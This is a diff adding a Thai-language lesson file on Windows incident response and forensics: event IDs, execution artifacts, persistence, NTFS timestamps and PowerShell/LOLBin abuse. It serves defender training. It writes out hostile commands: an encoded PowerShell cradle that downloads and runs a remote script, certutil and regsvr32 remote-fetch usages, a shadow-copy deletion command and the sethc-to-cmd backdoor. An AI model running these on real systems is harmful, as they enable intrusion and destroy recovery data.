@@ -1,0 +1,1232 @@
+lessons:
+  - concept: windows-event-logs
+    body_md: |
+      # Windows event logs and Sysmon
+
+      Event log คือบันทึกที่ระบบปฏิบัติการเขียนไว้ทุกครั้งที่เกิดเหตุการณ์ที่ถูกตั้งให้ audit ไว้ สำหรับ incident responder มันคือแหล่งหลักที่ตอบคำถามว่า "ใคร logon เข้ามา จากที่ไหน ด้วยวิธีอะไร และทำอะไรต่อ" แต่ทุก Event ID พิสูจน์ได้เฉพาะสิ่งที่มันบันทึก และจะมีอยู่ก็ต่อเมื่อ audit policy เปิดไว้เท่านั้น
+
+      ## แนวคิดหลัก
+
+      ไฟล์ log อยู่ที่ `C:\Windows\System32\winevt\Logs\` เช่น `Security.evtx`, `System.evtx` และ `Microsoft-Windows-Sysmon%4Operational.evtx`
+
+      **Security log ที่ต้องจำให้ขึ้นใจ**
+
+      | Event ID | ความหมาย | สิ่งที่ต้องดู |
+      |---|---|---|
+      | 4624 | logon สำเร็จ | `LogonType`, `TargetUserName`, `IpAddress`, `WorkstationName`, `AuthenticationPackageName`, `TargetLogonId` |
+      | 4625 | logon ล้มเหลว | `Status` / `SubStatus` เช่น `0xC000006A` (รหัสผ่านผิด), `0xC0000064` (ไม่มีชื่อผู้ใช้นี้) |
+      | 4634 / 4647 | logoff / ผู้ใช้สั่ง logoff | จับคู่กับ 4624 ผ่าน Logon ID เพื่อหาระยะเวลา session |
+      | 4648 | logon ด้วย explicit credentials | บันทึกบน**เครื่องต้นทาง** พร้อม `TargetServerName` และ process ที่ใช้ |
+      | 4672 | special privileges ถูกกำหนดให้ logon ใหม่ | บัญชีระดับ admin; ตามหลัง 4624 ด้วย Logon ID เดียวกัน |
+      | 4688 | สร้าง process | ต้องเปิด Audit Process Creation และต้องเปิดนโยบาย include command line แยกต่างหาก |
+      | 4697 | ติดตั้ง service | ต้องเปิด Audit Security System Extension |
+      | 4698 | สร้าง scheduled task | ต้องเปิด Audit Other Object Access Events; มี XML ของ task |
+      | 4720 | สร้างบัญชีผู้ใช้ | `SubjectUserName` คือคนสร้าง, `TargetUserName` คือบัญชีใหม่ |
+      | 4732 | เพิ่มสมาชิกเข้า security-enabled local group | เช่นกลุ่ม Administrators |
+      | 1102 | Security log ถูกล้าง | ใครล้าง (`SubjectUserName`) |
+
+      **Logon type** (ใน 4624/4625): 2 = interactive ที่หน้าเครื่อง, 3 = network (SMB, net use, PsExec ฝั่ง SMB), 4 = batch (scheduled task), 5 = service, 7 = unlock, 8 = NetworkCleartext (เช่น IIS basic auth), 9 = NewCredentials (`runas /netonly`), 10 = RemoteInteractive (RDP), 11 = CachedInteractive (ใช้ cached credentials ตอนติดต่อ DC ไม่ได้)
+
+      **System log**: 7045 = Service Control Manager บันทึกว่ามี service ใหม่ถูกติดตั้ง (เปิดเป็นค่าเริ่มต้น ต่างจาก 4697) และ 104 = log อื่นถูกล้าง
+
+      **Sysmon** (System Monitor ของ Sysinternals) เติมช่องว่างที่ log ปกติไม่มี: 1 = process create (มี hash, `ParentImage`, `CommandLine`), 3 = network connection, 11 = file create, 13 = registry value set, 22 = DNS query ทุก event มี `ProcessGuid` ที่ใช้เชื่อม event ของ process เดียวกันได้ และ `UtcTime` เป็น UTC เสมอ Sysmon บันทึกเฉพาะสิ่งที่ config อนุญาต ดังนั้นต้องรู้ว่า config กรองอะไรออกไป
+
+      ## ตัวอย่าง
+
+      บริษัท สยามโลจิสติกส์ จำกัด พบ alert ว่ามี service แปลกบนเซิร์ฟเวอร์ไฟล์ `FS01` ผู้ตอบสนองดึง log มาเรียงเวลา (เวลาเป็น UTC):
+
+      ```text
+      02:14:07  Security 4624  LogonType=3  TargetUserName=svc_backup  IpAddress=10.20.5.37  AuthenticationPackageName=NTLM  TargetLogonId=0x5A3F21
+      02:14:07  Security 4672  SubjectUserName=svc_backup  SubjectLogonId=0x5A3F21  PrivilegeList=SeDebugPrivilege ...
+      02:14:09  System   7045  ServiceName=WinSvcUpd  ImagePath=%SystemRoot%\Temp\wsu.exe  StartType=demand start  AccountName=LocalSystem
+      02:14:10  Security 4688  NewProcessName=C:\Windows\Temp\wsu.exe  ParentProcessName=C:\Windows\System32\services.exe
+      ```
+
+      การตีความ: บัญชี `svc_backup` logon ผ่านเครือข่ายจาก `10.20.5.37` ได้สิทธิ์ระดับ admin (4672 ที่ Logon ID ตรงกัน) จากนั้นสองวินาทีมี service ใหม่ชี้ไปที่ binary ใน Temp และ `services.exe` สั่งรันมัน รูปแบบนี้สอดคล้องกับการรันคำสั่งระยะไกลแบบ PsExec-style ขั้นต่อไปคือไปดู 4648 และ Sysmon 3 บนเครื่อง `10.20.5.37` เพื่อหาว่า process ใดเป็นต้นทาง
+
+      ## สมมติฐานและการตรวจสอบ
+
+      - สมมติฐาน "ผู้โจมตีเข้ามาทาง RDP" คาดว่าจะเห็น 4624 type 10 บนเครื่องเป้าหมาย ถ้าเห็นแต่ type 3 จาก IP นั้น ให้ตรวจ log ของ Remote Desktop (`TerminalServices-*`) เพิ่มก่อนสรุปไปทางใดทางหนึ่ง
+      - สมมติฐาน "credential ถูกใช้จากเครื่องอื่น" ทดสอบด้วยการหา 4648 บนเครื่องต้นทาง และเทียบ `IpAddress` กับ asset inventory
+      - สมมติฐาน "ผู้โจมตีลบร่องรอย" ทดสอบด้วย 1102 / 104 และช่องว่างของ `EventRecordID`
+      - **จุดบอด**: ไม่มี 4688 ไม่ได้แปลว่าไม่มี process ถูกรัน ถ้า audit ไม่ได้เปิด ไม่มี 4698 ไม่ได้แปลว่าไม่มี task ใหม่ และ log ที่ขนาดเล็กอาจถูกเขียนทับไปแล้ว ต้องตรวจ audit policy (`auditpol /get /category:*`) และช่วงเวลาที่ log ครอบคลุมก่อนสรุปจากความไม่มี
+
+      ## ข้อผิดพลาดที่พบบ่อย
+
+      - สับสน 4624 type 3 กับ type 10 แล้วสรุปว่าเป็น RDP ทั้งที่เป็นการเข้าถึง share
+      - ดู 4625 จำนวนมากแล้วสรุปว่า brute force สำเร็จ โดยไม่หา 4624 ของบัญชีเดียวกันหลังจากนั้น
+      - หา 4697 อย่างเดียว ทั้งที่ audit ไม่ได้เปิด ขณะที่ 7045 ใน System log มีอยู่แล้ว
+      - ไม่จับคู่ Logon ID ระหว่าง 4624, 4672, 4688 และ 4634 จึงไม่รู้ว่ากิจกรรมใดอยู่ใน session เดียวกัน
+      - ปนเวลา UTC ของ Sysmon กับเวลา local ของเครื่องที่ใช้ดู log
+
+      ## ในงานจริง
+
+      ใช้ KAPE หรือ Velociraptor เก็บ `.evtx` แล้ววิเคราะห์ด้วย EvtxECmd, Hayabusa หรือ Chainsaw (ซึ่งรัน Sigma rule ได้) หรือค้นใน SIEM; บนเครื่องที่ยังรันอยู่ใช้ `Get-WinEvent -FilterHashtable` สิ่งแรกที่ควรทำคือเช็กว่า audit อะไรเปิดอยู่และ log ย้อนไปได้ถึงเมื่อไหร่ ข้อคิด: *Event ID บอกว่าเกิดอะไร แต่ Logon ID, เวลา และ audit coverage บอกว่าเชื่อได้แค่ไหน*
+
+  - concept: execution-artifacts
+    body_md: |
+      # Evidence of execution
+
+      คำถามที่ถูกถามบ่อยที่สุดในการสืบสวนเครื่อง Windows คือ "ไฟล์นี้ถูกรันหรือไม่ เมื่อไหร่ และโดยใคร" Windows สร้าง artifact หลายชนิดที่เกี่ยวกับโปรแกรม แต่แต่ละชนิดพิสูจน์คนละระดับ: **การมีอยู่ (presence)**, **การรัน (execution)** หรือ **การมีปฏิสัมพันธ์ของผู้ใช้ (user interaction)** การรายงานผิดระดับคือข้อผิดพลาดที่ทำให้รายงานเสียความน่าเชื่อถือ
+
+      ## แนวคิดหลัก
+
+      | Artifact | ที่อยู่ | พิสูจน์อะไร | ข้อควรระวัง |
+      |---|---|---|---|
+      | Prefetch | `C:\Windows\Prefetch\<EXE>-<HASH>.pf` | การรัน: ชื่อ exe, run count, last run time (Win8+ เก็บได้ 8 ครั้งล่าสุด), ไฟล์ที่ถูกโหลดช่วงต้นของการรัน | ปิดเป็นค่าเริ่มต้นบน Windows Server; hash ขึ้นกับ path ของ exe |
+      | Shimcache (AppCompatCache) | `SYSTEM\CurrentControlSet\Control\Session Manager\AppCompatCache` | การมีอยู่ของไฟล์: full path และ last modified time ของไฟล์ | บน Windows 10/11 ไม่ใช่หลักฐานการรันโดยลำพัง; เวลาที่เห็นไม่ใช่เวลารัน; เขียนลง registry ตอน shutdown |
+      | Amcache | `C:\Windows\AppCompat\Programs\Amcache.hve` | การมีอยู่พร้อม SHA1, path, ข้อมูล publisher | มีรายการของไฟล์ที่ไม่เคยรันได้; ใช้ SHA1 pivot หา malware ได้ดี |
+      | UserAssist | `NTUSER.DAT\Software\Microsoft\Windows\CurrentVersion\Explorer\UserAssist\{GUID}\Count` | การรันโปรแกรม GUI ผ่าน Explorer โดยผู้ใช้คนนั้น: run count, last run time, focus time | ชื่อ value ถูกเข้ารหัส ROT13; ไม่บันทึกโปรแกรมที่รันจาก command line |
+      | BAM | `SYSTEM\CurrentControlSet\Services\bam\State\UserSettings\<SID>` (Windows 10 รุ่นใหม่) | การรัน: full path และเวลารันล่าสุด ผูกกับ SID ของผู้ใช้ | เก็บแค่ช่วงสั้น ไม่มีประวัติย้อนหลังยาว |
+      | SRUM | `C:\Windows\System32\sru\SRUDB.dat` | การใช้ทรัพยากรต่อแอปต่อผู้ใช้ รวมถึงจำนวน byte ที่ส่ง/รับ | บันทึกเป็นช่วงเวลา ไม่ใช่ทุก event; ต้อง parse ฐานข้อมูล ESE |
+      | LNK files | `%APPDATA%\Microsoft\Windows\Recent\` | ผู้ใช้เปิดไฟล์หรือโฟลเดอร์: target path, MAC times ของ target, volume serial, drive type | พิสูจน์การเปิดไฟล์ ไม่ใช่การรัน malware |
+      | Jump lists | `...\Recent\AutomaticDestinations\*.automaticDestinations-ms` | ไฟล์ที่เปิดผ่านแอปหนึ่ง ๆ (แยกตาม AppID) | พิสูจน์ user interaction กับไฟล์ |
+
+      หลักจำ: Prefetch, BAM และ UserAssist บอก **การรัน**; Shimcache และ Amcache บอก **การมีอยู่** (บน Windows สมัยใหม่); LNK, jump lists และ shellbags บอก **การเข้าถึงไฟล์หรือโฟลเดอร์โดยผู้ใช้**
+
+      ## ตัวอย่าง
+
+      ทีมของบริษัท สยามโลจิสติกส์ จำกัด สงสัยว่า `rclone.exe` ถูกใช้ขโมยข้อมูลจากเครื่อง `WS-FIN07` (Windows 11) ผลจากเครื่องมือ:
+
+      ```text
+      PECmd:     RCLONE.EXE-8F2A11C4.pf  RunCount=3  LastRun=2026-11-03 19:42:11  (previous: 19:10:05, 18:55:40)
+                 Files loaded include: \USERS\SOMCHAI\APPDATA\ROAMING\RCLONE\RCLONE.CONF
+      Amcache:   c:\users\public\rclone.exe  SHA1=<hash>
+      SrumECmd:  rclone.exe  User=S-1-5-21-...-1107  BytesSent=<large>  2026-11-03 19:00-20:00
+      ```
+
+      Prefetch ยืนยันว่ารันสามครั้งและโหลดไฟล์ config ของ rclone; Amcache ให้ SHA1 ไว้ค้นทั่วองค์กร; SRUM บอกว่าบัญชีใดและส่งข้อมูลออกมากในชั่วโมงนั้น แต่ไม่มี artifact ใดบอกว่าส่งไปที่ไหน ต้องไปดู config และ network evidence ต่อ
+
+      ## สมมติฐานและการตรวจสอบ
+
+      - "เครื่องมือถูกรันจริง" ยืนยันด้วย Prefetch หรือ BAM หรือ Sysmon 1 / 4688 ถ้ามีเพียง Shimcache หรือ Amcache ให้รายงานว่า "ไฟล์เคยอยู่บนเครื่อง" ไม่ใช่ "ถูกรัน"
+      - "ผู้ใช้เป็นคนเปิดเอง" ทดสอบด้วย UserAssist และ LNK/jump lists ซึ่งอยู่ใน hive ของผู้ใช้คนนั้น ถ้า process ถูกสร้างโดย service หรือ scheduled task จะไม่มี UserAssist
+      - **จุดบอด**: ไม่มี Prefetch บนเซิร์ฟเวอร์ไม่ได้แปลว่าไม่ได้รัน เพราะ Prefetch ปิดอยู่; ผู้โจมตีอาจลบไฟล์ `.pf`; Shimcache บนเครื่องที่ยังไม่ reboot อาจยังไม่มีรายการล่าสุดใน registry (อยู่ใน memory) และ exe ที่ถูกเปลี่ยนชื่อจะมี Prefetch ภายใต้ชื่อใหม่
+
+      ## ข้อผิดพลาดที่พบบ่อย
+
+      - เขียนในรายงานว่า "malware ถูกรันเมื่อ <เวลาใน Shimcache>" ทั้งที่เวลานั้นคือ last modified ของไฟล์
+      - ถือว่ารายการใน Amcache คือการรันเสมอ
+      - สรุปว่า "ไม่มีการรัน" เพราะไม่พบ Prefetch บน Windows Server
+      - ลืมว่า Prefetch hash ขึ้นกับ path จึงไม่เห็นว่า exe ชื่อเดียวกันรันจากสองที่
+      - ใช้ LNK ของเอกสารเป็นหลักฐานว่า macro ในเอกสารทำงาน (มันพิสูจน์เพียงว่าเอกสารถูกเปิด)
+
+      ## ในงานจริง
+
+      เก็บด้วย KAPE target `!SANS_Triage` หรือ Velociraptor แล้ว parse ด้วยเครื่องมือของ Eric Zimmerman: PECmd, AppCompatCacheParser, AmcacheParser, RECmd/Registry Explorer, SrumECmd, LECmd และ JLECmd จากนั้นนำทุกอย่างเข้า timeline เดียวกัน ข้อคิด: *เขียนให้ตรงกับระดับที่ artifact พิสูจน์ได้: มีอยู่ ถูกรัน หรือผู้ใช้เปิดเอง*
+
+  - concept: windows-persistence
+    body_md: |
+      # Windows persistence mechanisms
+
+      Persistence (การคงอยู่ในระบบ) คือวิธีที่ผู้โจมตีทำให้ code ของตัวเองกลับมารันได้หลัง reboot หรือหลังผู้ใช้ logoff ถ้าการกำจัด (eradication) พลาด persistence ไปแม้แต่จุดเดียว ผู้โจมตีจะกลับมาได้ การหา persistence จึงเป็นงานทั้งของการสืบสวนและการกำจัด
+
+      ## แนวคิดหลัก
+
+      | กลไก | ที่ตั้ง / หลักฐาน | Event ที่เกี่ยวข้อง |
+      |---|---|---|
+      | Run / RunOnce keys | `HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run`, `HKCU\...\Run`, รวม `WOW6432Node` | Sysmon 13 (registry value set) |
+      | Services | `HKLM\SYSTEM\CurrentControlSet\Services\<name>` ค่า `ImagePath`, `Start` (2 = automatic) | System 7045, Security 4697 |
+      | Scheduled tasks | XML ใน `C:\Windows\System32\Tasks\` และ `HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Schedule\TaskCache\Tree` / `\Tasks` | Security 4698; TaskScheduler/Operational 106 (registered), 200/201 (action started/completed) |
+      | WMI event subscription | `__EventFilter` + `__EventConsumer` (เช่น `CommandLineEventConsumer`, `ActiveScriptEventConsumer`) + `__FilterToConsumerBinding` ใน namespace `root\subscription`; เก็บใน `C:\Windows\System32\wbem\Repository\` | Sysmon 19/20/21; WMI-Activity/Operational 5861 |
+      | Startup folder | `%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup` และ `C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp` | Sysmon 11 |
+      | IFEO | `HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\<exe>` ค่า `Debugger` | Sysmon 13 |
+      | DLL search-order hijacking | DLL ปลอมวางในโฟลเดอร์ของแอปที่โหลด DLL ชื่อนั้นก่อนจะไปหาใน System32 | Sysmon 7 (image loaded) |
+
+      **WMI subscription** ประกอบด้วยสามส่วน: filter (เงื่อนไข เช่น "ทุกครั้งที่ระบบเปิดเครื่องได้ราว 5 นาที"), consumer (สิ่งที่ทำ เช่นรันคำสั่ง) และ binding ที่ผูกสองอย่างเข้าด้วยกัน มันไม่มีไฟล์ใน Startup และไม่มี Run key จึงมักหลุดจากการตรวจแบบผิวเผิน consumer ทำงานภายใต้ `WmiPrvSE.exe` ในสิทธิ์ SYSTEM
+
+      **IFEO Debugger** ทำให้เมื่อมีใครเรียก exe ตัวนั้น Windows จะรันโปรแกรมใน `Debugger` แทน ตัวอย่างคลาสสิกคือตั้งที่ `sethc.exe` หรือ `utilman.exe` ให้เป็น `cmd.exe` เพื่อเปิด shell ที่หน้า logon screen
+
+      **DLL search-order hijacking** อาศัยลำดับการค้นหา DLL: โฟลเดอร์ของแอปมาก่อน System32 สำหรับ DLL ที่ไม่อยู่ใน KnownDLLs หลักฐานคือ DLL ที่ไม่ได้ signed หรือ signer ไม่ตรง ในโฟลเดอร์ที่เขียนได้ ข้าง exe ที่ signed อย่างถูกต้อง
+
+      ## ตัวอย่าง
+
+      ผลจาก `autorunsc -a * -c -h -s -m` (ซ่อนรายการของ Microsoft) บนเครื่อง `WS-HR03`:
+
+      ```text
+      Entry Location: HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run
+      Entry: OneDriveUpdate
+      Image Path: C:\Users\nattaya\AppData\Roaming\Microsoft\OneDriveUpdate.exe
+      Signer: (Not verified)
+      Launch String: "C:\Users\nattaya\AppData\Roaming\Microsoft\OneDriveUpdate.exe" -bg
+      ```
+
+      ชื่อเลียนแบบของจริง แต่ OneDrive ของจริงถูก sign และไม่ได้อยู่ใต้ `Roaming\Microsoft\` โดยตรง จุดที่ต้องทำต่อ: หาเวลาที่ value ถูกเขียน (Sysmon 13 หรือ key last write time), หา SHA1 จาก Amcache แล้วค้นทั้งองค์กร และตรวจว่ามี persistence ชนิดอื่นซ้อนอยู่หรือไม่ ก่อนลบอะไรทั้งนั้น
+
+      ## สมมติฐานและการตรวจสอบ
+
+      - "มี persistence ระดับระบบ" เทียบกับ "มีเฉพาะระดับผู้ใช้": ระดับผู้ใช้ (HKCU Run, Startup ของผู้ใช้) ต้องการแค่สิทธิ์ผู้ใช้ ระดับระบบ (service, HKLM, WMI) บ่งว่าผู้โจมตีได้สิทธิ์ admin แล้ว ซึ่งเปลี่ยน scope และวิธี containment
+      - "ผู้โจมตีตั้งหลายจุด": มักพบ persistence สำรอง ดังนั้นการเจอหนึ่งจุดไม่ได้ปิดคำถาม ใช้การ stacking ผลของ Autoruns ข้ามเครื่องทั้งหมด รายการที่พบบนเครื่องไม่กี่เครื่องคือสิ่งที่ต้องดู
+      - **จุดบอด**: Autoruns บนเครื่องที่ติดแล้วอาจถูก rootkit หลอกได้ การตรวจจาก registry hive ที่เก็บแบบ offline ช่วยยืนยัน; task ที่ถูกซ่อน (เช่นลบ `SD` value ใน TaskCache\Tree) อาจไม่ปรากฏใน `schtasks /query` แต่ยังมีอยู่ใน registry
+
+      ## ข้อผิดพลาดที่พบบ่อย
+
+      - ลบ Run key ที่เจอแล้วประกาศว่ากำจัดเสร็จ โดยไม่ตรวจ WMI, services และ tasks
+      - ลบ persistence ก่อนเก็บหลักฐาน (เวลา, hash, ไฟล์) ทำให้สร้าง timeline ไม่ได้
+      - ไว้ใจชื่อที่ดูเหมือนของ Microsoft โดยไม่ดู signer และ path
+      - ไม่รู้ว่า WMI subscription เก็บใน repository ไม่ใช่ใน registry จึงค้นไม่เจอ
+      - ไม่ดูฝั่ง HKCU ของผู้ใช้ทุกคน (ต้องโหลด `NTUSER.DAT` ของแต่ละ profile)
+
+      ## ในงานจริง
+
+      ใช้ Sysinternals Autoruns/autorunsc (เปิด verify signatures และ hash), Velociraptor artifact สำหรับ autoruns และ WMI, `Get-CimInstance -Namespace root\subscription -ClassName __EventFilter` และ Registry Explorer กับ hive ที่เก็บมา แล้ว stack ผลข้ามเครื่อง ข้อคิด: *ทุก persistence ที่พบเป็นทั้งหลักฐานเวลาและ IOC สำหรับ scoping และต้องหาให้ครบทุกชนิดก่อนกำจัด*
+
+  - concept: ntfs-artifacts
+    body_md: |
+      # NTFS artifacts, timestamps and anti-forensics
+
+      ระบบไฟล์ NTFS เก็บ metadata มากกว่าที่ Explorer แสดง ทั้งเวลาหลายชุดต่อไฟล์ บันทึกการเปลี่ยนแปลง และสำเนาย้อนหลัง สิ่งเหล่านี้ทำให้ responder สร้าง timeline ได้แม้ผู้โจมตีพยายามลบหรือแก้ร่องรอย (anti-forensics)
+
+      ## แนวคิดหลัก
+
+      **$MFT** (Master File Table) มีหนึ่ง record ต่อไฟล์หรือโฟลเดอร์ แต่ละ record มี attribute สำคัญสองตัวที่มีเวลาชุดละสี่ค่า (**MACB**: Modified, Accessed, MFT entry Changed, Born/Created):
+
+      - **$STANDARD_INFORMATION ($SI, 0x10)**: เวลาที่ Explorer และ `dir` แสดง แก้ได้จาก user mode ผ่าน API อย่าง `SetFileTime` ซึ่งเครื่องมือ timestomping ใช้
+      - **$FILE_NAME ($FN, 0x30)**: เวลาที่ kernel ตั้งตอนสร้าง ย้าย หรือเปลี่ยนชื่อไฟล์ เครื่องมือทั่วไปแก้ไม่ได้โดยตรง
+
+      สัญญาณ **timestomping** (การปลอมเวลาไฟล์): $SI Created เก่ากว่า $FN Created, ค่าวินาทีย่อยของ $SI เป็นศูนย์ทั้งหมด (`.0000000`) เพราะเครื่องมือหลายตัวตั้งเวลาแค่ระดับวินาที, Sysmon Event ID 2 ("file creation time changed") และ `$UsnJrnl` มีเหตุผล `BASIC_INFO_CHANGE` ในช่วงนั้น ไม่มีสัญญาณใดสมบูรณ์ เพราะ $FN ก็ถูกทำให้เปลี่ยนได้เช่นกัน: เทคนิคที่เรียกว่า double timestomp คือแก้ $SI ก่อนแล้วย้ายหรือเปลี่ยนชื่อไฟล์ ซึ่งทำให้ kernel ตั้งเวลาใน $FN ใหม่ตามค่าใน $SI ที่ถูกปลอมไว้ ผลคือ $SI และ $FN ตรงกันทั้งที่เป็นเวลาปลอม; เครื่องมือที่ทำงานระดับ kernel หรือแก้ $MFT บน volume โดยตรง (raw disk access) ก็เขียน $FN ได้เช่นกัน ในกรณีเหล่านี้หลักฐานที่ยังขัดแย้งอยู่มักเป็น `FILE_CREATE` ใน $UsnJrnl ของ MFT entry เดียวกัน จึงต้องใช้หลายแหล่งร่วมกัน
+
+      **กฎเวลาที่ควรรู้**: เมื่อ copy ไฟล์ $SI Modified มักติดมาจากต้นฉบับ แต่ Created เป็นเวลาที่ copy จึงเห็น Created ใหม่กว่า Modified ได้ ซึ่งเป็นปกติของการ copy ไม่ใช่ timestomp; ส่วน Accessed time ไม่น่าเชื่อถือเพราะ Windows ปิดหรือจำกัดการอัปเดตไว้เพื่อประสิทธิภาพ
+
+      **$UsnJrnl:$J** (ใน `$Extend`): change journal ที่บันทึกชื่อไฟล์, MFT reference, เวลา และเหตุผล เช่น `FILE_CREATE`, `DATA_EXTEND`, `RENAME_OLD_NAME`/`RENAME_NEW_NAME`, `FILE_DELETE`, `BASIC_INFO_CHANGE`, `CLOSE` ขนาดจำกัดและวนเขียนทับ แต่มักเหลือร่องรอยของไฟล์ที่ถูกลบไปแล้ว
+
+      **$LogFile**: transaction log ของ metadata ช่วยกู้การเปลี่ยนแปลงล่าสุด ครอบคลุมช่วงเวลาสั้นกว่า $UsnJrnl
+
+      **Shellbags** (`UsrClass.dat\Local Settings\Software\Microsoft\Windows\Shell\BagMRU` และใน `NTUSER.DAT`): บันทึกโฟลเดอร์ที่ผู้ใช้เปิดผ่าน Explorer รวมโฟลเดอร์บน USB, network share และโฟลเดอร์ที่ถูกลบไปแล้ว
+
+      **Volume Shadow Copies (VSS)**: snapshot ของ volume ที่มีไฟล์, hive และ event log รุ่นเก่า ใช้กู้สิ่งที่ถูกลบหรือแก้ได้ ransomware จึงมักลบด้วย `vssadmin delete shadows /all /quiet` ก่อนเข้ารหัส
+
+      ## ตัวอย่าง
+
+      ไฟล์ `C:\Windows\System32\wbemsvc.dll` บน `FS01` ดูเก่าใน Explorer ผล MFTECmd:
+
+      ```text
+      FileName       Created0x10                  Created0x30                  SI<FN  uSecZeros
+      wbemsvc.dll    2019-03-19 04:45:12.0000000  2026-11-02 01:31:47.6620314  True   True
+      ```
+
+      $SI บอกปี 2019 แต่ $FN บอกว่าไฟล์ถูกสร้างใน path นี้เมื่อ 2026-11-02 และวินาทีย่อยของ $SI เป็นศูนย์ เป็นสัญญาณ timestomp ที่แข็งแรง ขั้นต่อไป: ดู $UsnJrnl ช่วง 01:31 เพื่อหา `FILE_CREATE` และ `BASIC_INFO_CHANGE` ของไฟล์นี้ และหา process ที่สร้างไฟล์จาก Sysmon 11 หรือ Sysmon 2
+
+      ## สมมติฐานและการตรวจสอบ
+
+      - "ไฟล์นี้ถูกวางระหว่างเหตุการณ์" ทดสอบด้วย $FN Created, `FILE_CREATE` ใน $UsnJrnl และ Sysmon 11 ไม่ใช่ด้วยเวลาใน Explorer
+      - "ผู้โจมตีลบเครื่องมือหลังใช้" ทดสอบด้วย `FILE_DELETE` ใน $UsnJrnl, MFT record ที่ยังไม่ถูกใช้ซ้ำ และ VSS
+      - "ผู้ใช้เปิดโฟลเดอร์ข้อมูลลับบน share" ทดสอบด้วย shellbags ซึ่งผูกกับผู้ใช้
+      - **จุดบอด**: $UsnJrnl ที่ถูกวนทับแล้วไม่มีข้อมูลเก่า; การไม่พบ VSS อาจเป็นเพราะถูกลบ ซึ่งตัวมันเองเป็นหลักฐาน; การที่ $SI กับ $FN ตรงกันไม่ได้พิสูจน์ว่าไม่มี timestomp
+
+      ## ข้อผิดพลาดที่พบบ่อย
+
+      - ใช้เวลาที่ Explorer แสดงเป็นความจริงโดยไม่เทียบ $FN
+      - เห็น Created ใหม่กว่า Modified แล้วกล่าวหาว่าเป็น timestomp ทั้งที่เป็นแค่การ copy
+      - สร้าง timeline จาก Accessed time
+      - ไม่เก็บ $UsnJrnl และ $LogFile มาด้วยใน triage collection
+      - mount image แบบเขียนได้ หรือเปิดไฟล์บนเครื่องต้นฉบับ ทำให้ metadata เปลี่ยน
+
+      ## ในงานจริง
+
+      เก็บ `$MFT`, `$J`, `$LogFile` ด้วย KAPE แล้ว parse ด้วย MFTECmd, ใช้ ShellBags Explorer (SBECmd) กับ hive ของผู้ใช้ และใช้ `vssadmin list shadows` หรือเครื่องมือ forensic เพื่อเข้าถึง VSS ใน image ข้อคิด: *เวลาเดียวโกหกได้ แต่หลายแหล่งที่สอดคล้องกันโกหกยาก*
+
+  - concept: powershell-lolbins
+    body_md: |
+      # PowerShell logging and living-off-the-land binaries
+
+      ผู้โจมตีสมัยใหม่ชอบใช้เครื่องมือที่มีอยู่แล้วใน Windows (living off the land) เช่น PowerShell, `certutil.exe`, `mshta.exe`, `rundll32.exe` เพราะเป็นไฟล์ signed ของ Microsoft ไม่ต้องวาง malware ใหม่ และกลมกลืนกับงานของ admin งานของ responder คือแยกการใช้งานปกติออกจากการใช้ในทางร้ายด้วย command line, parent process และ log ของ PowerShell
+
+      ## แนวคิดหลัก
+
+      **PowerShell logging** (log `Microsoft-Windows-PowerShell/Operational`):
+
+      - **4104 Script Block Logging**: บันทึกเนื้อหาของ script block ตอนที่ถูกส่งให้ engine รัน หมายความว่า code ที่ถูกถอด encoding หรือสร้างขึ้นตอน runtime จะปรากฏในรูปที่ถูกรันจริง script ยาวถูกแบ่งเป็นหลาย event (`Creating Scriptblock text (1 of N)`) โดยมี `ScriptBlock ID` เดียวกัน แม้ไม่ได้เปิดผ่าน policy, PowerShell 5 ก็บันทึก 4104 ระดับ Warning ให้ script block ที่มีคำที่เข้าข่ายน่าสงสัย
+      - **4103 Module Logging**: บันทึกรายละเอียด pipeline execution: คำสั่ง (`CommandInvocation`), พารามิเตอร์ และ `ContextInfo` เช่น Host Application และผู้ใช้
+      - **Transcription**: เขียน input/output ของ session เป็นไฟล์ข้อความในโฟลเดอร์ที่ตั้งไว้ เหมาะส่งไปเก็บบน share ส่วนกลาง
+      - Log เก่า `Windows PowerShell`: 400 (engine start) มี `HostApplication` และ `EngineVersion`; ถ้าเห็น `EngineVersion=2.0` บนเครื่องที่มี PowerShell 5 อาจเป็นการ downgrade เพื่อหลบ logging
+
+      **Encoded command**: `-EncodedCommand` (ย่อเป็น `-enc` หรือ `-e`) รับ Base64 ของข้อความ **UTF-16LE** ถอดได้ด้วย CyberChef (From Base64 แล้ว Decode text UTF-16LE) หรือดูตรงจาก 4104
+
+      **AMSI** (Antimalware Scan Interface): ส่งเนื้อหา script ที่ถูกถอดแล้วให้ antivirus ตรวจตอน runtime การตรวจพบของ Microsoft Defender ปรากฏใน `Microsoft-Windows-Windows Defender/Operational` event 1116 (ตรวจพบ) และ 1117 (ดำเนินการแล้ว) ความพยายามปิด AMSI เองก็มักถูก script block logging จับได้
+
+      **LOLBins ที่พบบ่อย** (ดูรายการเต็มที่โครงการ LOLBAS):
+
+      | Binary | การใช้ในทางร้ายที่ต้องจำได้ |
+      |---|---|
+      | `certutil.exe` | `-urlcache -split -f <url>` ดาวน์โหลด, `-decode` ถอด Base64 |
+      | `bitsadmin.exe` | `/transfer` ดาวน์โหลดผ่าน BITS |
+      | `mshta.exe` | รัน HTA/script จาก URL |
+      | `regsvr32.exe` | `/s /n /u /i:<url> scrobj.dll` รัน scriptlet จากระยะไกล |
+      | `rundll32.exe` | รัน export ของ DLL ที่ถูกวาง หรือ JavaScript |
+      | `wmic.exe` | `process call create` รันคำสั่ง ทั้งในเครื่องและบนเครื่องอื่น |
+
+      ## ตัวอย่าง
+
+      Sysmon 1 บน `WS-ACC12`:
+
+      ```text
+      Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+      CommandLine: powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADIAMwAvAGEALgBwAHMAMQAnACkA
+      ParentImage: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+      ```
+
